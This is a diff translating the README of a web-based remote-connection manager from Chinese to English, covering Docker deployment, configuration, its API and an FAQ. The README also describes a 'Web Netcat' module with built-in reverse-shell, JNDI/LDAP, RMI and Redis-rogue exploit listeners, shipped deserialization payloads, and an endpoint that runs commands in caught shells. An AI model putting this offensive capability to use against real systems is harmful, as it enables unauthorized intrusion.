-宿主机连不上 Docker Hub（`registry-1.docker.io` 超时 / 被 reset）时，`docker push` 会失败——推送由 dockerd 发起，不读命令行里的代理环境变量。可绕开守护进程，导出镜像后用 `crane` 经 SOCKS 代理直推：
+When the host cannot reach Docker Hub (`registry-1.docker.io` times out / gets reset), `docker push` fails — the push is performed by dockerd, which does not read proxy variables from the command line. To bypass the daemon, export the image and push it through a SOCKS proxy with `crane`:
 
 ```bash
 docker save remote-connect-manager:latest | gzip -1 > /tmp/rcm-image.tar.gz
-gunzip -c /tmp/rcm-image.tar.gz > /tmp/rcm-image.tar      # crane 需要未压缩的 OCI tar
+gunzip -c /tmp/rcm-image.tar.gz > /tmp/rcm-image.tar      # crane needs an uncompressed OCI tar
 
 HTTPS_PROXY=socks5://127.0.0.1:1081 ALL_PROXY=socks5://127.0.0.1:1081 \
   crane push /tmp/rcm-image.tar hktalent/remote-connect-manager:latest
@@ -422,13 +423,13 @@ HTTPS_PROXY=socks5://127.0.0.1:1081 \
   crane tag hktalent/remote-connect-manager:latest 20261118
 ```
 
-- 推之前先确认凭据：`crane auth login docker.io -u hktalent`（或沿用 Docker Desktop 已登录的 `~/.docker/config.json`）；可用 `docker-credential-desktop list` 确认 docker.io 条目是否真的存在。
-- 只验通链路不看凭据时，`curl --socks5-hostname 127.0.0.1:1081 -o /dev/null -w '%{http_code}' https://registry-1.docker.io/v2/` 返回 `401` 即说明出口可用。
+- Check credentials first: `crane auth login docker.io -u hktalent` (or reuse the `~/.docker/config.json` already logged in by Docker Desktop); `docker-credential-desktop list` tells you whether a docker.io entry really exists.
+- To verify only the link (not credentials), `curl --socks5-hostname 127.0.0.1:1081 -o /dev/null -w '%{http_code}' https://registry-1.docker.io/v2/` returning `401` means the egress path works.
 
-已发布到 Docker Hub（`linux/amd64`，digest `sha256:6a7c9611…`），可直接拉取运行：
+Already published on Docker Hub (`linux/amd64`, digest `sha256:6a7c9611…`), ready to pull and run:
 
 ```bash
-docker pull hktalent/remote-connect-manager:latest          # 或 :20261118
+docker pull hktalent/remote-connect-manager:latest          # or :20261118
 
 docker run -d --name remote-connect-manager \
   -p 8088:8080 \
@@ -438,137 +439,136 @@ docker run -d --name remote-connect-manager \
   hktalent/remote-connect-manager:latest
 ```
 
-> 单容器启动只有 SSH / VNC / Web Netcat 可用；RDP / Telnet 还需要一个 `guacd`（`docker run -d -p 4822:4822 guacamole/guacd:1.5.5`，并设 `GUACD_ADDR`），用 compose 更省事。
+> A single container gives you SSH / VNC / Web Netcat only; RDP / Telnet additionally need a `guacd` (`docker run -d -p 4822:4822 guacamole/guacd:1.5.5` plus `GUACD_ADDR`). Using compose is simpler.
 
-## 使用
+## Usage
 
-### 1. 用 docker compose 启动（推荐）
+### 1. Start with docker compose (recommended)
 
 ```bash
 cd remote-connect-manager
 docker compose up -d --build
 ```
 
-启动后访问：<http://localhost:8088>
+Then open: <http://localhost:8088>
 
-compose 会拉起两个容器：
+compose brings up two containers:
 
-- `remote-connect-manager`：主服务，宿主机 `8088` → 容器 `8080`。
-- `rcm-guacd`：`guacamole/guacd:1.5.5`，供 RDP / Telnet 使用。
+- `remote-connect-manager`: the main service, host `8088` → container `8080`.
+- `rcm-guacd`: `guacamole/guacd:1.5.5`, serving RDP / Telnet.
 
-默认挂载与参数（见 [docker-compose.yml](docker-compose.yml)）：
+Default mounts and settings (see [docker-compose.yml](docker-compose.yml)):
 
-| 项 | 说明 |
+| Item | Description |
 | --- | --- |
-| `./data:/app/data` | 配置、密钥、截图持久化到宿主机 |
-| `${HOME}/.ssh:/host-ssh:ro` | 只读挂载宿主机 SSH 目录，启动时自动导入私钥 |
-| `./data/rdp-drive:/tmp/rcm-drive` | 两个容器共用，RDP 共享盘落地目录（浏览器显示下载的文件都在这） |
-| `PORT=8080` | 容器内监听端口 |
-| `GUACD_ADDR=guacd:4822` | RDP / Telnet 使用的 guacd 地址 |
-| `NETCAT_PUBLIC_HOST` | Web Netcat 种子监听里 LDAP `javaCodeBase` 的对外主机，取自 `.env`（默认 `127.0.0.1`，打靶时改成目标机能访问的 IP） |
-| `8888 / 6379 / 1389 / 8090 / 1099` | 内置 exp 监听：反弹 shell / Redis Rogue / LDAP-JNDI / JNDI CodeBase / RMI，换端口时两边同步改 |
-| `9000-9010` | Web Netcat 通用监听区间，自己新建的监听只有落在这个区间（或照样补映射）才能从宿主机访问 |
-| `host.docker.internal:host-gateway` | 让容器能访问宿主机上的虚拟机 / 端口转发 |
+| `./data:/app/data` | config, keys and screenshots persisted on the host |
+| `${HOME}/.ssh:/host-ssh:ro` | host SSH directory mounted read-only, keys imported automatically at startup |
+| `./data/rdp-drive:/tmp/rcm-drive` | shared by both containers, the RDP shared drive root (files downloaded in the browser live here) |
+| `PORT=8080` | listen port inside the container |
+| `GUACD_ADDR=guacd:4822` | guacd address used by RDP / Telnet |
+| `NETCAT_PUBLIC_HOST` | externally visible host for the LDAP `javaCodeBase` in the Web Netcat seed listeners, taken from `.env` (`127.0.0.1` by default; set it to an IP the target can reach when attacking) |
+| `8888 / 6379 / 1389 / 8090 / 1099` | built-in exp listeners: reverse shell / Redis Rogue / LDAP-JNDI / JNDI CodeBase / RMI; change both sides together |
+| `9000-9010` | generic Web Netcat listener range; listeners you create must use a port inside it (or add a matching mapping) to be reachable from the host |
+| `host.docker.internal:host-gateway` | lets the container reach virtual machines / forwarded ports on the host |
 
-改端口只需改 compose 里的 `"8088:8080"` 左侧，例如 `"9090:8080"`。
+To change the port just edit the left side of `"8088:8080"` in compose, e.g. `"9090:8080"`.
 
-### 2. 独立运行（Windows / macOS / Linux，免 Docker）
+### 2. Standalone (Windows / macOS / Linux, no Docker)
 
-到 [Releases](https://github.com/hktalent/remote-connect-manager/releases) 下载对应平台的包，解压后在**同一个目录**里运行（配置、密钥、截图默认写在当前目录的 `data/`）：
+Download the package for your platform from [Releases](https://github.com/hktalent/remote-connect-manager/releases), unpack it and run it **in the same directory** (config, keys and screenshots are written to `data/` in the current directory by default):
 
 **macOS / Linux**
 
 ```bash
-tar -xzf remote-connect-manager_<版本>_<平台>_<架构>.tar.gz
+tar -xzf remote-connect-manager_<version>_<platform>_<arch>.tar.gz
 chmod +x remote-connect-manager
-./remote-connect-manager              # 默认 :8080
-PORT=9090 ./remote-connect-manager    # 换端口
+./remote-connect-manager              # default :8080
+PORT=9090 ./remote-connect-manager    # different port
 ```
 
-> macOS 首次运行若提示「无法验证开发者」，右键 → 打开，或执行 `xattr -d com.apple.quarantine ./remote-connect-manager`。
+> If macOS reports "cannot verify the developer" on first run, right-click → Open, or run `xattr -d com.apple.quarantine ./remote-connect-manager`.
 
 **Windows**
 
 ```powershell
-# 解压 zip 后，在解压目录打开 PowerShell
+# after unpacking the zip, open PowerShell in that directory
 .\remote-connect-manager.exe
-# 换端口
+# different port
 $env:PORT=9090; .\remote-connect-manager.exe
 ```
 
-打开 <http://127.0.0.1:8080> 即可使用。
+Open <http://127.0.0.1:8080> and start using it.
 
-独立运行的注意事项：
+Notes for standalone mode:
 
-- **数据目录跟随工作目录**：`data/connections.db`、`data/keys/`、`data/screenshots/` 都相对于启动时的当前目录。建议在固定目录里启动（Windows 快捷方式需设置「起始位置」），迁移时拷 `data/` 即可。
-- **密钥来源**：会自动扫描 `$HOME/.ssh`（Windows 为 `C:\Users\<你>\.ssh`）；想扫描其它目录用 `SSH_SCAN_DIR` 指定。
-- **RDP 依赖 guacd**：SSH / VNC 开箱可用，RDP 需要本机或局域网内有 `guacd`：
+- **The data directory follows the working directory**: `data/connections.db`, `data/keys/`, `data/screenshots/` are all relative to the current directory at startup. Start it from a fixed directory (Windows shortcuts need "Start in" set), and copy `data/` when migrating.
+- **Key source**: `$HOME/.ssh` is scanned automatically (Windows: `C:\Users\<you>\.ssh`); use `SSH_SCAN_DIR` to scan a different directory.
+- **RDP depends on guacd**: SSH / VNC work out of the box, RDP needs a `guacd` on the machine or the LAN:
 
 ```bash
-docker run -d --name guacd -p 4822:4822 guacamole/guacd:1.5.5   # 只需这一个容器
+docker run -d --name guacd -p 4822:4822 guacamole/guacd:1.5.5   # only this one container
 GUACD_ADDR=127.0.0.1:4822 ./remote-connect-manager
 ```
 
-- **生产环境**建议关闭 Gin 调试输出：`GIN_MODE=release ./remote-connect-manager`。
-- 版本号来自编译期注入，启动日志第一行会打印（如 `remote-connect-manager v1.0.0`）。
+- In **production** turn off Gin's debug output: `GIN_MODE=release ./remote-connect-manager`.
+- The version string comes from build-time injection and is printed on the first log line (e.g. `remote-connect-manager v1.0.0`).
 
-### 3. 配置一条连接
+### 3. Configure a connection
 
-1. 点右上角「+ 新建连接」，选择类型（SSH / VNC / RDP / Telnet），填主机、端口、用户名。
-2. SSH 选「密钥」认证并挑一把密钥；私钥带口令的话在密码栏填口令。VNC / RDP / Telnet 直接填密码。
-3. 保存后点击卡片即可连接。终端里正常操作，窗口大小变化会同步到远端。
-4. 想切回卡片视图点 `↘`（会话不中断），想结束会话点 `✕`（关闭后卡片背景自动更新为该会话最后一屏）。
+1. Click "+ new connection" at the top-right, pick a type (SSH / VNC / RDP / Telnet) and fill in host, port and username.
+2. For SSH choose "key" authentication and pick a key; if the private key has a passphrase, put it in the password field. For VNC / RDP / Telnet just enter the password.
+3. Save, then click the card to connect. Work in the terminal as usual; window resizes are synced to the remote side.
+4. Click `↘` to go back to the card view (the session keeps running), or `✕` to end the session (the card background is refreshed to the last screen automatically).
 
-### 4. 密钥
+### 4. Keys
 
-点右上角「密钥管理」：
+Click "key management" at the top-right:
 
-- 「扫描 ~/.ssh」重新扫描并导入新密钥；
-- 「生成新密钥」按名称生成一对新密钥；
-- 每个密钥可「复制公钥」（粘到目标机器 `~/.ssh/authorized_keys`）、「编辑」（改名 / 改内容）、「删除」。
+- "scan ~/.ssh" rescans and imports new keys;
+- "generate new key" creates a key pair with the given name;
+- each key can "copy public key" (paste into `~/.ssh/authorized_keys` on the target), "edit" (rename / change content) or "delete".
 
-密钥文件实际存放在 `data/keys/`，来源目录可通过环境变量 `SSH_SCAN_DIR` 指定（默认依次尝试 `/host-ssh`、`$HOME/.ssh`）。
+Key files actually live in `data/keys/`; the source directory can be set with the `SSH_SCAN_DIR` environment variable (by default `/host-ssh` then `$HOME/.ssh`).
 
-## 环境变量
+## Environment variables
 
-| 变量 | 默认值 | 说明 |
+| Variable | Default | Description |
 | --- | --- | --- |
-| `PORT` | `8080` | HTTP 监听端口 |
-| `GUACD_ADDR` | `127.0.0.1:4822` | guacd 地址，RDP 使用 |
-| `SSH_SCAN_DIR` | `/host-ssh` → `$HOME/.ssh` | 密钥扫描目录 |
-| `NETCAT_PUBLIC_HOST` | `127.0.0.1` | Web Netcat 生成 LDAP `javaCodeBase` 用的对外地址（目标机能访问到的本机 IP） |
-| `NETCAT_PAYLOAD_SEED` | 可执行文件旁的 `payloads/` | 内置 payload 的种子目录，首次启动复制到 `data/netcat-payloads/`（已存在不覆盖） |
+| `PORT` | `8080` | HTTP listen port |
+| `GUACD_ADDR` | `127.0.0.1:4822` | guacd address, used by RDP |
+| `SSH_SCAN_DIR` | `/host-ssh` → `$HOME/.ssh` | key scan directory |
+| `NETCAT_PUBLIC_HOST` | `127.0.0.1` | externally visible address used by Web Netcat to build the LDAP `javaCodeBase` (a local IP the target can reach) |
+| `NETCAT_PAYLOAD_SEED` | `payloads/` next to the executable | seed directory for built-in payloads, copied to `data/netcat-payloads/` on first start (existing files are not overwritten) |
 
-## 配置说明
+## Configuration reference
 
-### 数据目录
+### Data directory
 
-所有运行时数据都在启动目录的 `data/` 下（Docker 部署时对应容器内 `/app/data`）：
+All runtime data lives under `data/` in the startup directory (inside the container it is `/app/data`):
 
 ```
 data/
-├── connections.db        # 连接配置，实际是 JSON 数组（不是 SQLite）
-├── keys/                 # 密钥库
-│   ├── id_rsa            # 私钥（文件名即密钥名）
-│   ├── id_rsa.pub        # 公钥
-│   └── .manifest.json    # 密钥来源记录：{ "id_rsa": "/Users/you/.ssh/id_rsa" }
-├── screenshots/          # 卡片背景图：<连接ID>_<纳秒时间戳>.jpg|png（每连接只保留最新一张）
-├── netcat.json           # Web Netcat 监听配置（端口、模式、规则、自动命令集）
-├── netcat-payloads/      # 规则 / CodeBase 引用的 payload（启动时从仓库 payloads/ 自动灌入）
+├── connections.db        # connection config, actually a JSON array (not SQLite)
+├── keys/                 # key store
+│   ├── id_rsa            # private key (the filename is the key name)
+│   ├── id_rsa.pub        # public key
+│   └── .manifest.json    # key source record: { "id_rsa": "/Users/you/.ssh/id_rsa" }
+├── screenshots/          # card backgrounds: <connection-id>_<nanosecond-timestamp>.jpg|png (only the latest per connection is kept)
+├── netcat.json           # Web Netcat listener config (ports, modes, rules, auto command sets)
+├── netcat-payloads/      # payloads referenced by rules / CodeBase (seeded from the repo's payloads/ at startup)
 ```
 
-项目根 `payloads/` 是随镜像发布的载荷源（`exp.so`、`Exploit.class`、`spark-rce.jar`、`cc1/cc6/cc9/cb1` 等），见「内置 Exp Payload」。
+The repository's top-level `payloads/` is the payload source shipped with the image (`exp.so`, `Exploit.class`, `spark-rce.jar`, `cc1/cc6/cc9/cb1`, …), see "Built-in Exp payloads".
 
+### Connection config (`data/connections.db`)
 
-### 连接配置（`data/connections.db`）
-
-每次请求都会重新读取该文件，因此**直接编辑 JSON 也能生效**（改完刷新页面即可，无需重启）。格式：
+The file is re-read on every request, so **editing the JSON directly also works** (refresh the page afterwards, no restart needed). Format:
 
 ```json
 [
   {
     "id": "0b6f3c1e-9a2d-4b7c-8f10-3d1a2b3c4d5e",
-    "name": "戴尔kali",
+    "name": "Dell-kali",
     "type": "ssh",
     "host": "192.168.0.121",
     "port": 22,
@@ -585,124 +585,124 @@ data/
 ]
 ```
 
-| 字段 | 说明 |
+| Field | Description |
 | --- | --- |
-| `id` | UUID，新建时自动生成 |
-| `name` | 卡片显示名 |
+| `id` | UUID, generated on creation |
+| `name` | card display name |
 | `type` | `ssh` / `vnc` / `rdp` / `telnet` |
-| `host` / `port` | 目标地址；RDP 默认 3389，VNC 5900，SSH 22，Telnet 23 |
-| `username` | 登录用户（VNC 可留空） |
-| `auth_type` | `key` 或 `password`（SSH 生效） |
-| `key_name` | 引用 `data/keys/` 下的密钥名；私钥带口令时口令填在 `password` |
-| `password` | VNC / RDP / Telnet 密码，或 SSH 密钥口令 |
-| `width` / `height` / `security` | RDP / VNC 画面参数，缺省由服务端决定（1280×720、`any`） |
-| `color_depth` | RDP 色深：`24`（默认）/ `16`（推荐，省带宽）/ `8`（极速），分辨率不变只降颜色精度 |
-| `vnc_quality` | VNC 画质：`high` / `medium`（默认）/ `low`，映射 noVNC 的 `qualityLevel` 与 `compressionLevel` |
-| `screenshot` | 卡片背景图地址，由程序自动写入，不要手填 |
+| `host` / `port` | target address; RDP defaults to 3389, VNC 5900, SSH 22, Telnet 23 |
+| `username` | login user (may be empty for VNC) |
+| `auth_type` | `key` or `password` (SSH only) |
+| `key_name` | name of a key under `data/keys/`; if the key has a passphrase, put it in `password` |
+| `password` | VNC / RDP / Telnet password, or the SSH key passphrase |
+| `width` / `height` / `security` | RDP / VNC display parameters, defaults decided by the server (1280×720, `any`) |
+| `color_depth` | RDP color depth: `24` (default) / `16` (recommended, saves bandwidth) / `8` (fastest); resolution unchanged, only color precision drops |
+| `vnc_quality` | VNC quality: `high` / `medium` (default) / `low`, mapped to noVNC's `qualityLevel` and `compressionLevel` |
+| `screenshot` | card background URL, written by the program — do not fill it in manually |
 
-> `data/connections.db` 里可能含明文密码，请当作敏感文件保护（Docker 部署时它落在宿主机 `./data`）。
+> `data/connections.db` may contain plaintext passwords; treat it as a sensitive file (in the Docker deployment it lives in `./data` on the host).
 
-### 密钥文件
+### Key files
 
-- 密钥名必须能通过文件名安全校验（字母、数字、`_`、`-`、`.`），改名会同步更新所有引用它的连接。
-- 从 `~/.ssh` 扫描时：能解析的私钥会推导公钥；加密私钥（`-----BEGIN ... ENCRYPTED-----`）也会导入并标记「加密」，连接时用口令解锁；同名不同内容会加 `_<sha256前6位>` 后缀，不会覆盖已有密钥。
-- `.pub` 文件、`config`、`known_hosts*`、`authorized_keys*` 会被跳过。
+- Key names must pass filename safety checks (letters, digits, `_`, `-`, `.`); renaming updates every connection that references the key.
+- When scanning `~/.ssh`: parseable private keys get their public key derived; encrypted private keys (`-----BEGIN ... ENCRYPTED-----`) are imported and marked "encrypted", unlocked with the passphrase when connecting; same name with different content gets a `_<first 6 of sha256>` suffix instead of overwriting.
+- `.pub` files, `config`, `known_hosts*` and `authorized_keys*` are skipped.
 
-### 端口与运行参数
+### Ports and runtime parameters
 
-| 变量 | 默认 | 说明 |
+| Variable | Default | Description |
 | --- | --- | --- |
-| `PORT` | `8080` | 监听端口（Docker compose 里映射为宿主机 `8088`） |
-| `GUACD_ADDR` | `127.0.0.1:4822` | RDP / Telnet 使用的 guacd 地址 |
-| `TUNNEL_PORT_BASE` | `20000` | SSH 端口转发可用区间起点 |
-| `TUNNEL_PORT_MAX` | `20010` | SSH 端口转发可用区间终点（compose 已映射该区间） |
-| `RCM_DRIVE_PATH` | `/tmp/rcm-drive` | RDP 共享盘目录（同时作为 guacd 的 `drive-path` 与本地下载源） |
-| `SSH_SCAN_DIR` | `/host-ssh` → `$HOME/.ssh` | 启动时扫描导入密钥的目录 |
-| `NETCAT_PUBLIC_HOST` | `127.0.0.1` | LDAP 种子监听里 `javaCodeBase` 的主机部分（`http://<HOST>:8090/`），容器里要设成目标机能访问到的宿主机 IP |
-| `NETCAT_PAYLOAD_SEED` | 可执行文件旁的 `payloads/` | 内置 exp 载荷的种子目录，启动时复制进 `data/netcat-payloads/` |
-| `GIN_MODE` | `debug` | 设为 `release` 关闭调试日志 |
+| `PORT` | `8080` | listen port (mapped to host `8088` in docker compose) |
+| `GUACD_ADDR` | `127.0.0.1:4822` | guacd address used by RDP / Telnet |
+| `TUNNEL_PORT_BASE` | `20000` | start of the SSH port forwarding range |
+| `TUNNEL_PORT_MAX` | `20010` | end of the SSH port forwarding range (compose already maps it) |
+| `RCM_DRIVE_PATH` | `/tmp/rcm-drive` | RDP shared drive directory (also guacd's `drive-path` and the local download source) |
+| `SSH_SCAN_DIR` | `/host-ssh` → `$HOME/.ssh` | directory scanned for keys at startup |
+| `NETCAT_PUBLIC_HOST` | `127.0.0.1` | host part of `javaCodeBase` in the LDAP seed listener (`http://<HOST>:8090/`); in a container set it to a host IP the target can reach |
+| `NETCAT_PAYLOAD_SEED` | `payloads/` next to the executable | seed directory for built-in exp payloads, copied into `data/netcat-payloads/` at startup |
+| `GIN_MODE` | `debug` | set to `release` to turn off debug logs |
 
-> Web Netcat 的监听端口由每个监听自己配置（1-65535），与 `PORT` 无关；Docker 部署时需要在 compose 里把这些端口映射到宿主机，否则外部连不进来。
+> Web Netcat listener ports are configured per listener (1-65535) and unrelated to `PORT`; in the Docker deployment they must be mapped in compose, otherwise nothing outside can reach them.
 
-## API 一览
+## API overview
 
-| 方法 | 路径 | 说明 |
+| Method | Path | Description |
 | --- | --- | --- |
-| GET | `/api/connections` | 连接列表（不含密码 / 私钥） |
-| GET/POST | `/api/connections`、`/api/connections/:id` | 查询 / 新建 / 修改 / 删除配置 |
-| GET/POST | `/api/connections/:id/screenshot` | 取截图地址 / 上传截图（`{"data":"data:image/jpeg;base64,..."}`） |
-| GET | `/api/keys`、`/api/keys/:name`、`/api/keys/:name/public` | 密钥列表 / 私钥详情 / 公钥 |
-| POST | `/api/keys/generate`、`/api/keys/import`、`/api/keys/scan` | 生成 / 导入 / 扫描密钥 |
-| PUT/DELETE | `/api/keys/:name` | 编辑（含改名）/ 删除密钥 |
-| GET | `/api/readme` | 项目 README（「关于」弹窗渲染用） |
-| GET | `/api/sftp/:id/list?path=` | 列出远端目录 |
-| GET | `/api/sftp/:id/download?path=` | 下载远端文件 |
-| POST | `/api/sftp/:id/upload` | 上传文件（multipart：`file` + `path`，可选 `rel` 为相对 `path` 的目标路径，用于文件夹上传，父目录自动创建） |
-| POST | `/api/sftp/:id/mkdir`、`/api/sftp/:id/remove` | 新建目录 / 删除（支持批量：`{"paths":[{"path":"/a","dir":false},…]}`，返回 `removed` / `failed`，仍兼容旧的单个 `path`） |
-| GET | `/api/ssh/:id/cwd` | 该 SSH 会话的 shell 当前目录（`{"cwd":"…","known":true}`，SFTP 面板据此定位）。来源优先级：提示符里的目录 > `cd` 跟踪 > 远端 `pwd` 校正 |
-| GET/POST | `/api/tunnels` | 隧道列表 / 新建（`connection_id`、`remote_host`、`remote_port`） |
-| DELETE | `/api/tunnels/:id` | 关闭隧道 |
-| GET | `/api/rdp-drive/list?path=` | 列出 RDP 共享盘（guacd `drive-path`）目录 |
-| GET | `/api/rdp-drive/download?path=` | 下载共享盘文件（支持 Range） |
-| GET/POST | `/api/netcat/listeners` | 网络监听列表（含运行状态、统计数据）/ 新建监听 |
-| PUT/DELETE | `/api/netcat/listeners/:id` | 修改（运行中会重启生效）/ 删除监听 |
-| POST | `/api/netcat/listeners/:id/start`、`/stop` | 启停监听 |
-| GET | `/api/netcat/listeners/:id/sessions`、`/events` | 该监听的会话列表 / 事件流水 |
-| GET/DELETE | `/api/netcat/sessions`、`/api/netcat/sessions/:id` | 全部会话 / 断开指定会话 |
-| POST | `/api/netcat/sessions/:id/exec` | 在会话里执行命令（`{"cmd":"id"}`） |
-| GET/POST/DELETE | `/api/netcat/payloads`、`/api/netcat/payloads/:name` | 列出 / 上传（multipart `file`）/ 删除 payload 文件 |
-| WS | `/ws/ssh/:id?cwd=…`、`/ws/vnc/:id`、`/ws/guacamole/:id`、`/ws/telnet/:id` | SSH / VNC / RDP / Telnet 会话通道；SSH 的 `cwd` 参数已废弃（保留兼容但忽略：不会再据此 exec/注入任何命令） |
-| WS | `/ws/netcat/:sessionId` | 把浏览器终端挂到某条 nc 会话（先回放历史，再双向透传） |
+| GET | `/api/connections` | connection list (without passwords / private keys) |
+| GET/POST | `/api/connections`, `/api/connections/:id` | list / create / update / delete config |
+| GET/POST | `/api/connections/:id/screenshot` | get screenshot URL / upload a screenshot (`{"data":"data:image/jpeg;base64,..."}`) |
+| GET | `/api/keys`, `/api/keys/:name`, `/api/keys/:name/public` | key list / private key detail / public key |
+| POST | `/api/keys/generate`, `/api/keys/import`, `/api/keys/scan` | generate / import / scan keys |
+| PUT/DELETE | `/api/keys/:name` | edit (including rename) / delete a key |
+| GET | `/api/readme` | project README (rendered by the "about" dialog; `?lang=zh` for the Chinese version) |
+| GET | `/api/sftp/:id/list?path=` | list a remote directory |
+| GET | `/api/sftp/:id/download?path=` | download a remote file |
+| POST | `/api/sftp/:id/upload` | upload a file (multipart: `file` + `path`, optional `rel` as the target path relative to `path`, used for folder uploads, parent directories created automatically) |
+| POST | `/api/sftp/:id/mkdir`, `/api/sftp/:id/remove` | create directory / delete (batch supported: `{"paths":[{"path":"/a","dir":false},…]}`, returns `removed` / `failed`, the old single `path` still works) |
+| GET | `/api/ssh/:id/cwd` | the shell current directory of that SSH session (`{"cwd":"…","known":true}`; the SFTP panel uses it to align). Source priority: directory in the prompt > `cd` tracking > remote `pwd` correction |
+| GET/POST | `/api/tunnels` | tunnel list / create (`connection_id`, `remote_host`, `remote_port`) |
+| DELETE | `/api/tunnels/:id` | close a tunnel |
+| GET | `/api/rdp-drive/list?path=` | list the RDP shared drive (guacd `drive-path`) |
+| GET | `/api/rdp-drive/download?path=` | download from the shared drive (Range supported) |
+| GET/POST | `/api/netcat/listeners` | listener list (with running state and statistics) / create |
+| PUT/DELETE | `/api/netcat/listeners/:id` | update (running listeners restart with the change) / delete |
+| POST | `/api/netcat/listeners/:id/start`, `/stop` | start / stop a listener |
+| GET | `/api/netcat/listeners/:id/sessions`, `/events` | that listener's sessions / event stream |
+| GET/DELETE | `/api/netcat/sessions`, `/api/netcat/sessions/:id` | all sessions / disconnect a session |
+| POST | `/api/netcat/sessions/:id/exec` | run a command in a session (`{"cmd":"id"}`) |
+| GET/POST/DELETE | `/api/netcat/payloads`, `/api/netcat/payloads/:name` | list / upload (multipart `file`) / delete payload files |
+| WS | `/ws/ssh/:id?cwd=…`, `/ws/vnc/:id`, `/ws/guacamole/:id`, `/ws/telnet/:id` | SSH / VNC / RDP / Telnet session channels; the SSH `cwd` parameter is deprecated (accepted for compatibility but ignored: no exec and no command injection based on it) |
+| WS | `/ws/netcat/:sessionId` | attach the browser terminal to an nc session (replay history first, then stream both ways) |
 
-## 常见问题
+## FAQ
 
-**RDP 连不上 / 报 guacd 相关错误**：确认 `rcm-guacd` 容器在运行（`docker ps`），且 `GUACD_ADDR` 指向正确；非 Docker 部署需自行启动 `guacd`。
+**RDP does not connect / guacd-related errors**: make sure the `rcm-guacd` container is running (`docker ps`) and `GUACD_ADDR` points to the right place; non-Docker deployments must start `guacd` themselves.
 
-**RDP 卡顿 / 画面延迟**：编辑该连接，把「画质」调成 16 位或 8 位（分辨率不变），保存后**重连**生效；如果仍然卡，再考虑降低 `width`/`height` 或改善链路。默认已优先使用 WebP/JPEG 有损编码。
+**RDP stutters / lags**: edit the connection and set "quality" to 16-bit or 8-bit (resolution unchanged), then **reconnect** for it to take effect; if it still lags, consider lowering `width`/`height` or improving the link. WebP/JPEG lossy encoding is already preferred by default.
 
-**VNC 卡顿**：编辑该连接，把「画质」调成「流畅」（颜色精度下降、压缩加强），重连生效。
+**VNC stutters**: edit the connection, set "quality" to "smooth" (lower color precision, stronger compression) and reconnect.
 
-**RDP 上传的文件在哪**：点会话工具栏的「⇪」选择文件，文件进入远端共享盘 `rcm`——Windows 在 `\\tsclient\rcm`，xrdp 在 `~/thinclient_drives/rcm`。反向下载在会话工具栏的「🖴」面板里，看到的就是同一个共享盘。
+**Where do RDP uploads go**: click "⇪" in the session toolbar and pick files; they land in the remote shared drive `rcm` — `\\tsclient\rcm` on Windows, `~/thinclient_drives/rcm` on xrdp. Downloads go through the "🖴" panel in the same toolbar, which shows the same shared drive.
 
-**远端复制的文本没进本地剪贴板**：HTTPS 下用 `navigator.clipboard`，HTTP 下自动降级为 `execCommand('copy')`；部分浏览器会拦截后台写入，点一下页面再复制一次即可。
+**Text copied on the remote side does not reach the local clipboard**: over HTTPS `navigator.clipboard` is used, over HTTP it falls back to `execCommand('copy')`; some browsers block background writes — click the page once and copy again.
 
-**Telnet 安全性**：Telnet 无加密，账号密码明文传输，只建议在可信内网或 SSH 隧道内使用。
+**Telnet security**: Telnet is unencrypted and sends credentials in plaintext; use it only on a trusted internal network or inside an SSH tunnel.
 
-**隧道端口访问不到**：确认宿主机端口已映射（`docker port remote-connect-manager` 应包含 20000-20010），并检查目标端口在远端是否监听（如 `ss -lntp`）；隧道只转发 TCP。
+**Tunnel ports are unreachable**: check that the host ports are mapped (`docker port remote-connect-manager` should include 20000-20010) and that the target port is listening on the remote side (e.g. `ss -lntp`); tunnels only forward TCP.
 
-**SSH 连上后过一会自己断开**：先看状态灯是否变红。服务端已内置 30 秒 keepalive；若仍断开，通常是目标机 `sshd` 的 `ClientAliveInterval`/`ClientAliveCountMax` 太小、或中间有设备做空闲清理（有些云 NAT 60 秒即回收），可在目标机 `/etc/ssh/sshd_config` 里加大 `ClientAliveInterval 60`、`ClientAliveCountMax 6`。断开后点工具栏 **↻** 重连即可，不需要重新建连接。
+**SSH disconnects by itself after a while**: first check whether the status light turned red. The server has a 30-second keepalive built in; if it still drops, the target's `sshd` usually has too small `ClientAliveInterval`/`ClientAliveCountMax`, or a device in between cleans up idle connections (some cloud NATs reclaim after 60 s). Raise them in `/etc/ssh/sshd_config` on the target: `ClientAliveInterval 60`, `ClientAliveCountMax 6`. After a drop, click **↻** in the toolbar — no need to recreate the connection.
 
-**SFTP 面板打不开或报权限错误**：SFTP 用的是连接配置里的同一账号与密钥；确认该账号有目标目录权限，且远端 sshd 未禁用 sftp 子系统（`Subsystem sftp ...`）。
+**The SFTP panel will not open or reports permission errors**: SFTP uses the same account and key as the connection config; make sure the account has permission on the target directory and that the remote sshd has not disabled the sftp subsystem (`Subsystem sftp ...`).
 
-**SFTP 打开后不是我 shell 里的那个目录**：先看你的提示符里是否带路径（`[/home/kali]`、`[~/work]` 都能识别）；提示符不带路径时才回退到输入里的 `cd` 跟踪，此时 `pushd`、`tmux`/`screen` 内切换、脚本里 `cd` 无法推断，会落到家目录或最近的父目录——直接在路径栏输入目标路径即可。多标签页同时连同一台机器时以最后一次 `cd`/提示符为准。
+**The SFTP panel opens in a different directory than my shell**: check whether your prompt contains a path (`[/home/kali]`, `[~/work]` are both recognized); only when the prompt has no path does it fall back to `cd` tracking, in which case `pushd`, directory changes inside `tmux`/`screen` and `cd` inside scripts cannot be inferred and it lands in the home directory or the nearest parent — just type the target path in the path bar. With several tabs connected to the same machine, the last one (`cd` or prompt) wins.
 
-**「同步到本地」没反应 / 文件拖不出去**：两者依赖 Chromium 专有 API（File System Access、`DownloadURL`），Firefox 与 Safari 不支持，且页面必须通过 HTTPS 或 localhost 打开。拖出一次只能带一个文件，文件夹请用「同步到本地」。
+**"Sync to local" does nothing / files cannot be dragged out**: both rely on Chromium-specific APIs (File System Access, `DownloadURL`) unsupported by Firefox and Safari, and the page must be served over HTTPS or localhost. Dragging out carries one file at a time; use "sync to local" for folders.
 
-**按 `Cmd+V` 粘贴没反应**：确认焦点在会话窗口内（点一下终端画面），且浏览器加载的是带版本号的最新前端；若仍无反应，强制刷新（`Cmd+Shift+R`）清掉旧缓存。配置弹窗里的输入框仍使用浏览器默认粘贴。
+**`Cmd+V` does nothing**: make sure the focus is inside the session window (click the terminal), and that the browser loaded the current versioned frontend; if it still does not work, force a refresh (`Cmd+Shift+R`) to clear the old cache. Inputs in the config dialog still use the browser's default paste.
 
